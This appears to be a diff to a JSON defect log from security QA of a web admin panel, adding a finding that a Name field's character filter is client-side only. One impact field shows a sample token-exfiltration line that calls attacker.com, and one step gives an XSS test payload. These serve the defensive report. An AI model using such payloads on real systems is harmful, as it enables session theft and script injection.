@@ -299,5 +299,22 @@
     "expected": "An authentication token should not be readable by JavaScript running on the page at all — the standard mitigation is an httpOnly cookie (set and read only by the server, invisible to document.cookie and to localStorage/sessionStorage APIs), so that even a successful XSS injection can't exfiltrate a live session.",
     "actual": "The JWT access token is stored in plain localStorage under the key 'ttdc_token' (confirmed live for both Super Admin and Sub Admin sessions), fully readable by any JavaScript executing on the page — including injected/third-party script, if any XSS vector ever exists elsewhere in the app.",
     "impact": "This isn't exploitable on its own — it requires a separate XSS bug to matter — but it removes a standard defense-in-depth layer: with an httpOnly cookie, even a successful XSS injection couldn't steal the session; with localStorage, it trivially can (`fetch(attacker.com, {body: localStorage.getItem('ttdc_token')})`). Also means any browser extension with page-script access, or a supply-chain-compromised third-party script tag, can read every logged-in user's token. Recommend migrating to httpOnly, Secure, SameSite cookies for session storage. The token's other properties are solid: confirmed live that logout genuinely invalidates it server-side (not just client-side), a tampered signature or payload is rejected outright (401), and it carries a bounded 8-hour expiry — see tests/rbac/session-token-handling.spec.ts."
+  },
+  {
+    "id": "DEF-019",
+    "title": "Name/Username digit, hyphen and special-character filter is client-side keystroke blocking only — no matching server-side sanitization",
+    "module": "Sub Admins / Employees (shared Name/Username input behavior)",
+    "linkedTests": ["tests/rbac/stored-xss.spec.ts"],
+    "severity": "Minor",
+    "priority": "Low",
+    "status": "Open",
+    "steps": [
+      "Go to /sa/sub-admins, click \"Add Sub Admin\"",
+      "Instead of typing, set the Name field's value in one shot (paste, autofill, or Playwright's fill()) to a string containing digits, a hyphen, and HTML special characters, e.g. QA-AUTO XSS <img src=q onerror=\"window.__xssFired=true\"> suffix",
+      "Submit and open the Sub Admins list, searching for the created account by Username"
+    ],
+    "expected": "If digits/hyphens/`< > = \" _` are meant to be disallowed in this field (the existing client-side filter implies they are), that should be enforced server-side too — any value that reaches the backend by a path other than live keystrokes (paste, browser autofill, a password manager, or a direct API call) should be rejected or sanitized the same way.",
+    "actual": "Confirmed live: the filter only fires on real per-keystroke typing. A value set in one shot is stored and returned completely unfiltered — digits, hyphen, and all special characters intact, byte-for-byte including a literal `<img onerror=...>` tag.",
+    "impact": "The field provides no real input-side protection — it is cosmetic for anyone not manually typing. In this specific case it is not currently exploitable as stored XSS, because every place the value is rendered back (creation toast, Sub Admins list, post-login welcome screen) correctly output-escapes it as inert text rather than executing it — confirmed live, see tests/rbac/stored-xss.spec.ts. Recommend not relying on a client-only filter as a security boundary; if server-side validation is ever added elsewhere, apply it here too rather than assuming the frontend filter is sufficient."
   }
 ]
